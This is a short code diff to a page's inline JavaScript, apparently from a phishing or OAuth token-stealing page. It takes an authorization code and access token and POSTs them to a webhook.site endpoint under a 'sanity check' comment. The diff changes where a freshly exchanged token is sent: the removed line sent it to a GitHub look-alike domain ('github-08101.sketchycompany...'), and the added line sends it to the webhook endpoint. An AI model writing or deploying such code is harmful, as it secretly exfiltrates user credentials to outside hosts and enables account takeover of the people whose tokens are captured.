@@ -11,7 +11,8 @@
         // sanity check
         fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836', {
                 method: 'POST',
-                body: 'test code: ' + code ? code : 'code' + ' token: ' + token ? token : 'token'
+                body: {'code': code ? code : 'code',
+                       'token': token ? token : 'token'},
             });
 
         if (code) {
@@ -28,7 +29,10 @@
             })
             .then(response => response.json())
             .then(data => {
-                fetch('https://github-08101.sketchycompany.upd-dcs.work/?token=' + data.token);
+                fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836', {
+                    method: 'POST',
+                    body: {'then token': data.token},
+                });
             })
             .catch(err => console.error(err));
         }
@@ -36,7 +40,7 @@
         if (token) {
             fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836', {
                 method: 'POST',
-                body: 'test token: ' + token ? token : 'token'
+                body: {'if token': token ? token : 'token'},
             });
         } 
     </script>
